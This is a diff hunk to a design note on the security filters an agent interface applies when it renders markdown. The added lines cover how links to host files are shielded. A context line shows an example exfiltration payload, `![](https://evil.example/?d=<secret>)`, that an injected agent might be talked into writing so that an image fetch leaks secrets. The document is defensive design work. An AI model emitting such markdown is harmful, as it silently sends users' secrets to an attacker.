@@ -3389,6 +3389,12 @@ Five filters sit on the replay/live path, and compose. Keep them distinct:
   roots draws `image unavailable`, never a fetch against the page origin. `data:` images stay dropped
   by sanitize, as before. Both markdown renderers must pass `MARKDOWN_REHYPE_PLUGINS`: one that keeps
   Streamdown's defaults silently loses every local image.
+- **A markdown link to a host file is shielded the same way.** Harden replaces a link it rejects
+  with its text plus ` [blocked]`, and it rejects bare relative paths (`art/x.png`), `file://` URLs and
+  `path:line` targets before `Link` ever sees them. The same plugin moves every href `parseFileLink`
+  reads as a file onto `https://local-link.invalid/`; `Link` decodes it into the editor-opening button,
+  and with no file opener it draws plain text, never an anchor to the reserved host. Web, `mailto:`,
+  anchor and script hrefs are not shielded and stay harden's to judge.
 - **A remote markdown image is never loaded, only linked.** An `<img>` fetches the moment it renders,
   so markdown an agent was talked into writing (`![](https://evil.example/?d=<secret>)`) would
   exfiltrate with zero clicks. `MarkdownImage` renders any `http(s)` source other than the shielded
